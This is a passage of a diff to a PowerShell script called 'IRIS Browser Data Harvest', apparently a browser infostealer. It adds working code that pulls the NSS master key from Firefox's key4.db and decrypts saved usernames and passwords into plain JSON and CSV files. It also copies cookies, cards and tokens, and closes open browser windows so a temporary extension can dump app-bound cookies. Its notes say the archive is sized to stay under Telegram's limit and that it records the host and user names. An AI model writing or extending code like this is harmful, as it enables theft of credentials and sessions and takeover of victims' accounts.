       family = $family
       profile = $profile
-      dir = $profileDir.FullName
+      dir = $full
+      cookiesDb = if ($hasCookies) { $cookiesDb } else { $null }
     }) | Out-Null
 
-    $tmpDbDir = Join-Path $WorkDir ("ff-" + [Guid]::NewGuid().ToString("N").Substring(0, 8))
-    New-Item -ItemType Directory -Force -Path $tmpDbDir | Out-Null
-    $tmpDb = Join-Path $tmpDbDir "cookies.sqlite"
-    try {
-      Copy-Item -LiteralPath $cookiesDb -Destination $tmpDb -Force
-      foreach ($suffix in @("-wal", "-shm")) {
-        $side = $cookiesDb + $suffix
-        if (Test-Path -LiteralPath $side) {
-          Copy-Item -LiteralPath $side -Destination ($tmpDb + $suffix) -Force
+    $dest = Join-Path (Join-Path $stageDir $family) $profile
+    New-Item -ItemType Directory -Force -Path $dest | Out-Null
+    $count = 0
+    if ($hasCookies) {
+      $tmpDb = $null
+      try {
+        # Copy-DbForRead handles shared copies, WAL/SHM sidecars and VSS
+        # fallback when the browser holds an exclusive lock. If the copy still
+        # fails, read the live DB directly (Firefox usually permits it).
+        try { $tmpDb = Copy-DbForRead $cookiesDb } catch { $tmpDb = $null }
+        $readDb = if ($tmpDb) { $tmpDb } else { $cookiesDb }
+        $ffCookies = Read-FirefoxCookies -DbPath $readDb
+        $count = Write-CookieFiles -Dir $dest -Cookies $ffCookies -Browser $family -Profile $profile -ExpiryUnit unix
+        if ($tmpDb) {
+          Copy-Item -LiteralPath $tmpDb -Destination (Join-Path $dest "cookies.sqlite") -Force
+          foreach ($suffix in @("-wal", "-shm")) {
+            if (Test-Path -LiteralPath ($tmpDb + $suffix)) {
+              try { Copy-Item -LiteralPath ($tmpDb + $suffix) -Destination (Join-Path $dest ("cookies.sqlite" + $suffix)) -Force } catch {}
+            }
+          }
         }
+      } catch {
+        Write-Log "Firefox profile '$profile' cookie read failed: $($_.Exception.Message)"
+      } finally {
+        if ($tmpDb) { Remove-Item -LiteralPath (Split-Path -Parent $tmpDb) -Recurse -Force -ErrorAction SilentlyContinue }
       }
-
-      $ffCookies = Read-FirefoxCookies -DbPath $tmpDb
-      $dest = Join-Path (Join-Path $stageDir $family) $profile
-      New-Item -ItemType Directory -Force -Path $dest | Out-Null
-      $count = Write-CookieFiles -Dir $dest -Cookies $ffCookies -Browser $family -Profile $profile -ExpiryUnit unix
-      Copy-Item -LiteralPath $cookiesDb -Destination (Join-Path $dest "cookies.sqlite") -Force
-
-      $summary.Add([ordered]@{
-        browser = $family
-        profile = $profile
-        cookies = $count
-        folder  = "$family/$profile"
-        boundSession = $false
-      }) | Out-Null
-      $totalCookies += $count
-      $ffFound++
-      Write-Log ("  {0}/{1}: {2} cookies" -f $family, $profile, $count)
-    } catch {
-      Write-Log "Firefox profile '$profile' failed: $($_.Exception.Message)"
-    } finally {
-      Remove-Item -LiteralPath $tmpDbDir -Recurse -Force -ErrorAction SilentlyContinue
     }
+    $summary.Add([ordered]@{
+      browser = $family
+      profile = $profile
+      cookies = $count
+      folder  = "$family/$profile"
+      boundSession = $false
+    }) | Out-Null
+    $totalCookies += $count
+    $ffFound++
+    Write-Log ("  {0}/{1}: {2} cookies" -f $family, $profile, $count)
   }
 }
 
 if ($ffFound -eq 0) {
-  Write-Log "Firefox: no profiles with cookies.sqlite found."
+  Write-Log "Firefox: no profiles found."
 }
 
 function Export-FirefoxProfileData {
@@ -2253,7 +3046,7 @@ function Export-FirefoxProfileData {
 
   $dataDir = Join-Path $Dest "data"
   New-Item -ItemType Directory -Force -Path $dataDir | Out-Null
-  foreach ($name in @("places.sqlite", "formhistory.sqlite", "logins.json", "key4.db", "extensions.json", "prefs.js")) {
+  foreach ($name in @("places.sqlite", "formhistory.sqlite", "logins.json", "logins.db", "key4.db", "signons.sqlite", "cert9.db", "extensions.json", "prefs.js")) {
     Copy-FileIfExists (Join-Path $SrcDir $name) $dataDir | Out-Null
   }
 
@@ -2382,28 +3175,214 @@ ORDER BY timesUsed DESC
     }
   }
 
+  # Decrypt NSS logins (key4.db -> master key -> logins.json / signons.sqlite).
+  $ffKey = $null
+  $key4Src = Join-Path $SrcDir "key4.db"
+  if (Test-Path -LiteralPath $key4Src) {
+    $kdb = $null
+    try {
+      $kdb = Copy-DbForRead $key4Src
+      $meta = @(Invoke-SqliteRowsSafe -DbPath $kdb -MaxRows 5 -Sql "SELECT item1, item2 FROM metadata WHERE id = 'password'")
+      $priv = @(Invoke-SqliteRowsSafe -DbPath $kdb -MaxRows 50 -Sql "SELECT a11, a102 FROM nssPrivate")
+      if ($meta.Count -gt 0) {
+        $globalSalt = [byte[]]$meta[0].item1
+        $item2 = [byte[]]$meta[0].item2
+        $a11 = $null
+        $haveA11 = $false
+        $cka = [byte[]](0xf8,0,0,0,0,0,0,0,0,0,0,0,0,0,0,1)
+        foreach ($row in $priv) {
+          if ($null -eq $row.a11) { continue }
+          $blob = [byte[]]$row.a11
+          if (-not $blob -or $blob.Length -eq 0) { continue }
+          if (-not $haveA11) { $a11 = $blob; $haveA11 = $true }
+          $aid = [byte[]]$row.a102
+          if ($aid -and $aid.Length -eq $cka.Length) {
+            $same = $true
+            for ($bi = 0; $bi -lt $cka.Length; $bi++) {
+              if ($aid[$bi] -ne $cka[$bi]) { $same = $false; break }
+            }
+            if ($same) { $a11 = $blob; $haveA11 = $true; break }
+          }
+        }
+        if ($haveA11) {
+          $ffKey = [IrisNss]::GetMasterKey($globalSalt, $item2, $a11, $FirefoxMasterPassword)
+        }
+      }
+    } catch {
+      Write-Log "    Firefox key4.db decrypt failed: $($_.Exception.Message)"
+    } finally {
+      if ($kdb) { Remove-Item -LiteralPath (Split-Path -Parent $kdb) -Recurse -Force -ErrorAction SilentlyContinue }
+    }
+  }
+
+  $list = New-Object System.Collections.Generic.List[object]
+  $seenLogins = @{}
   $loginsSrc = Join-Path $SrcDir "logins.json"
   if (Test-Path -LiteralPath $loginsSrc) {
     try {
       $logins = Get-Content -LiteralPath $loginsSrc -Raw -Encoding UTF8 | ConvertFrom-Json
-      $list = New-Object System.Collections.Generic.List[object]
       foreach ($login in @($logins.logins)) {
         if ($null -eq $login) { continue }
+        $user = ""
+        $pw = ""
+        $decrypted = $false
+        $enctype = 1
+        try { if ($null -ne $login.enctype) { $enctype = [int]$login.enctype } } catch { $enctype = 1 }
+        if ($ffKey -and $login.encryptedUsername -and $login.encryptedPassword -and $enctype -ne 0) {
+          try {
+            $user = [IrisNss]::DecryptLoginValue([string]$login.encryptedUsername, $ffKey)
+            $pw = [IrisNss]::DecryptLoginValue([string]$login.encryptedPassword, $ffKey)
+            $decrypted = $true
+          } catch {
+            Write-Log ("    Firefox login decrypt failed for {0}: {1}" -f $login.hostname, $_.Exception.Message)
+          }
+        }
+        $url = [string]$login.hostname
+        $key = "$url|$user|$pw"
+        if ($seenLogins.ContainsKey($key)) { continue }
+        $seenLogins[$key] = $true
         $list.Add([pscustomobject]@{
-          hostname        = $login.hostname
-          formSubmitURL   = $login.formSubmitURL
-          httpRealm       = $login.httpRealm
-          usernameField   = $login.usernameField
-          passwordField   = $login.passwordField
-          timesUsed       = $login.timesUsed
-          timeLastUsed    = (ConvertFrom-UnixMicroTimeIso $login.timeLastUsed)
-          timeCreated     = (ConvertFrom-UnixMicroTimeIso $login.timeCreated)
+          url               = $url
+          user              = $user
+          password          = $pw
+          source            = "firefox"
+          decrypted         = $decrypted
+          hostname          = $url
+          formSubmitURL     = $login.formSubmitURL
+          httpRealm         = $login.httpRealm
+          usernameField     = $login.usernameField
+          passwordField     = $login.passwordField
+          timesUsed         = $login.timesUsed
+          timeLastUsed      = (ConvertFrom-UnixMicroTimeIso $login.timeLastUsed)
+          timeCreated       = (ConvertFrom-UnixMicroTimeIso $login.timeCreated)
+          encryptedUsername = $login.encryptedUsername
+          encryptedPassword = $login.encryptedPassword
         }) | Out-Null
       }
-      Write-JsonFile (Join-Path $Dest "passwords.json") $list.ToArray()
-      $stats.passwords = $list.Count
     } catch {
-      Write-Log "    Firefox login export failed: $($_.Exception.Message)"
+      Write-Log "    Firefox logins.json export failed: $($_.Exception.Message)"
+    }
+  }
+
+  # Firefox 135+ stores logins in logins.db (loginsL/loginsM tables). The
+  # encrypted username/password live in the JSON secFields column.
+  $loginsDbSrc = Join-Path $SrcDir "logins.db"
+  if (Test-Path -LiteralPath $loginsDbSrc) {
+    $ldb = $null
+    try {
+      try { $ldb = Copy-DbForRead $loginsDbSrc } catch { $ldb = $loginsDbSrc }
+      foreach ($tbl in @("loginsL", "loginsM")) {
+        $tableExists = @(Invoke-SqliteRowsSafe -DbPath $ldb -MaxRows 5 -Sql "SELECT name FROM sqlite_master WHERE type='table' AND name='$tbl'")
+        if ($tableExists.Count -eq 0) { continue }
+        $where = if ($tbl -eq "loginsL") { " WHERE is_deleted = 0" } else { "" }
+        $rows = @(Invoke-SqliteRowsSafe -DbPath $ldb -MaxRows 10000 -Sql "SELECT origin, httpRealm, formActionOrigin, usernameField, passwordField, timesUsed, timeCreated, timeLastUsed, secFields FROM $tbl$where")
+        foreach ($r in $rows) {
+          $user = ""
+          $pw = ""
+          $decrypted = $false
+          $sec = $null
+          try { if ($r.secFields) { $sec = $r.secFields | ConvertFrom-Json } } catch { $sec = $null }
+          $encUser = $null
+          $encPass = $null
+          if ($sec) {
+            if ($sec.username) { $encUser = [string]$sec.username }
+            elseif ($sec.encryptedUsername) { $encUser = [string]$sec.encryptedUsername }
+            if ($sec.password) { $encPass = [string]$sec.password }
+            elseif ($sec.encryptedPassword) { $encPass = [string]$sec.encryptedPassword }
+          }
+          if ($ffKey -and $encUser -and $encPass) {
+            try {
+              $user = [IrisNss]::DecryptLoginValue($encUser, $ffKey)
+              $pw = [IrisNss]::DecryptLoginValue($encPass, $ffKey)
+              $decrypted = $true
+            } catch {
+              Write-Log ("    Firefox logins.db decrypt failed for {0}: {1}" -f $r.origin, $_.Exception.Message)
+            }
+          }
+          $url = [string]$r.origin
+          $key = "$url|$user|$pw"
+          if ($seenLogins.ContainsKey($key)) { continue }
+          $seenLogins[$key] = $true
+          $list.Add([pscustomobject]@{
+            url               = $url
+            user              = $user
+            password          = $pw
+            source            = "firefox"
+            decrypted         = $decrypted
+            hostname          = $url
+            formSubmitURL     = $r.formActionOrigin
+            httpRealm         = $r.httpRealm
+            usernameField     = $r.usernameField
+            passwordField     = $r.passwordField
+            timesUsed         = $r.timesUsed
+            timeLastUsed      = (ConvertFrom-UnixMicroTimeIso $r.timeLastUsed)
+            timeCreated       = (ConvertFrom-UnixMicroTimeIso $r.timeCreated)
+            encryptedUsername = $encUser
+            encryptedPassword = $encPass
+          }) | Out-Null
+        }
+      }
+    } catch {
+      Write-Log "    Firefox logins.db export failed: $($_.Exception.Message)"
+    } finally {
+      if ($ldb -and $ldb -ne $loginsDbSrc) {
+        Remove-Item -LiteralPath (Split-Path -Parent $ldb) -Recurse -Force -ErrorAction SilentlyContinue
+      }
+    }
+  }
+
+  # Older Firefox profiles use signons.sqlite instead of logins.json.
+  $signonsSrc = Join-Path $SrcDir "signons.sqlite"
+  if (Test-Path -LiteralPath $signonsSrc) {
+    $sdb = $null
+    try {
+      $sdb = Copy-DbForRead $signonsSrc
+      $rows = @(Invoke-SqliteRowsSafe -DbPath $sdb -MaxRows 10000 -Sql "SELECT hostname, encryptedUsername, encryptedPassword, encType FROM moz_logins")
+      foreach ($r in $rows) {
+        $user = ""
+        $pw = ""
+        $decrypted = $false
+        $enctype = 1
+        try { if ($null -ne $r.encType) { $enctype = [int]$r.encType } } catch { $enctype = 1 }
+        if ($ffKey -and $r.encryptedUsername -and $r.encryptedPassword -and $enctype -ne 0) {
+          try {
+            $eu = if ($r.encryptedUsername -is [byte[]]) { [Text.Encoding]::ASCII.GetString($r.encryptedUsername) } else { [string]$r.encryptedUsername }
+            $ep = if ($r.encryptedPassword -is [byte[]]) { [Text.Encoding]::ASCII.GetString($r.encryptedPassword) } else { [string]$r.encryptedPassword }
+            $user = [IrisNss]::DecryptLoginValue($eu, $ffKey)
+            $pw = [IrisNss]::DecryptLoginValue($ep, $ffKey)
+            $decrypted = $true
+          } catch {}
+        }
+        $url = [string]$r.hostname
+        $key = "$url|$user|$pw"
+        if ($seenLogins.ContainsKey($key)) { continue }
+        $seenLogins[$key] = $true
+        $list.Add([pscustomobject]@{
+          url = $url; user = $user; password = $pw; source = "firefox"; decrypted = $decrypted
+          hostname = $url; encryptedUsername = $r.encryptedUsername; encryptedPassword = $r.encryptedPassword
+        }) | Out-Null
+      }
+    } catch {
+      Write-Log "    Firefox signons.sqlite export failed: $($_.Exception.Message)"
+    } finally {
+      if ($sdb) { Remove-Item -LiteralPath (Split-Path -Parent $sdb) -Recurse -Force -ErrorAction SilentlyContinue }
+    }
+  }
+
+  if ($list.Count -gt 0) {
+    Write-JsonFile (Join-Path $Dest "passwords.json") $list.ToArray()
+    $csv = New-Object System.Text.StringBuilder
+    [void]$csv.AppendLine("url,user,password,source")
+    foreach ($p in $list) {
+      $u = ([string]$p.url).Replace('"', '""')
+      $n = ([string]$p.user).Replace('"', '""')
+      $w = ([string]$p.password).Replace('"', '""')
+      [void]$csv.AppendLine("`"$u`",`"$n`",`"$w`",`"$($p.source)`"")
+    }
+    Write-TextFile (Join-Path $Dest "passwords.csv") $csv.ToString()
+    $stats.passwords = @($list | Where-Object { $_.password }).Count
+    if (-not $ffKey) {
+      Write-Log "    Firefox logins kept encrypted (primary password or no key4.db)."
     }
   }
 
@@ -2454,8 +3433,8 @@ Each browser/profile folder has:
   cards.json       Credit/debit cards, decrypted where possible
   addresses.json   Saved addresses (Chromium)
   extensions.json  Installed extensions with name, version, enabled flag
-  passwords.json   Decrypted passwords (Chromium) / encrypted logins (Firefox)
-  passwords.csv    Spreadsheet form of the Chromium passwords
+  passwords.json   Decrypted passwords (Chromium and Firefox family)
+  passwords.csv    Spreadsheet form of the decrypted passwords
   tokens.json      Decrypted tokens (Chromium, if present)
   data/            Raw browser stores (History, Web Data, Bookmarks,
                    Preferences, Login Data, Local Storage, Session Storage,
@@ -2486,17 +3465,27 @@ Notes
   Opera, Opera GX, Yandex, Thorium, Chromium, SRWare Iron and more) are read
   natively from their own Local State key; only profiles with a cookie
   database are listed.
-* Edge 159 app-bound cookies are read by launching Edge itself with the
-  original user-data-dir and a temporary unpacked extension, which decrypts
-  them through chrome.cookies.getAll(). Any open Edge windows are closed
-  briefly for this pass; the real profile directory is used so Edge's ABE
-  key stays valid.
-* Firefox cookies are read from cookies.sqlite (unencrypted). Firefox logins
-  are copied raw (logins.json + key4.db) because Firefox uses NSS.
-* Large extensions (over 8 MB each, 25 MB total) are listed but not copied.
-* IndexedDB is not included by default to keep the archive small.
-* Opera/Vivaldi/Yandex and other Chromium forks are read natively by this
-  script instead of ChromElevator.
+* Edge 159 app-bound cookies (and any Chromium profile whose cookie DB is
+  locked or empty) are read by launching that browser with the original
+  user-data-dir and a temporary unpacked extension, which returns cookies
+  through chrome.cookies.getAll(). Open windows of that browser family are
+  closed briefly for this pass; the real profile directory is used so app-
+  bound encryption keys stay valid.
+* Firefox-family cookies are read from cookies.sqlite (unencrypted) with the
+  same VSS/WAL-safe snapshot path as Chromium; both second and millisecond
+  expiry formats are normalised. Firefox-family passwords are decrypted from
+  logins.json, logins.db and signons.sqlite with the NSS key in key4.db
+  (3DES-CBC and AES-256-CBC). If a primary password is set, pass it with
+  -FirefoxMasterPassword; otherwise the logins are kept encrypted.
+* Chromium passwords are read from BOTH Login Data and Login Data For
+  Account for every profile and browser, merged with ChromElevator's output.
+  Profiles without a cookie DB are still harvested for passwords/history.
+* Large extensions (over 8 MB each, 12 MB total) are listed but not copied.
+* IndexedDB, service-worker and extension origin stores are included under
+  shared size caps to keep the archive under Telegram's limit.
+* Vivaldi, Copilot, Yandex, Opera and other Chromium forks are read natively
+  by this script; if a running browser locks its cookie DB, a temporary
+  extension pass lets the browser itself return its cookies and SameSite values.
 
 ChromElevator output:
 $(($script:LogLines | Where-Object { $_ -match "ChromElevator|Chromium|Firefox|Workspace" }) -join "`r`n")
@@ -2524,7 +3513,7 @@ try {
 
 $manifest = [ordered]@{
   tool         = "IRIS Browser Data Harvest"
-  version      = "2.1"
+  version      = "3.0"
   hostname     = $env:COMPUTERNAME
   user         = $env:USERNAME
   os           = $osName
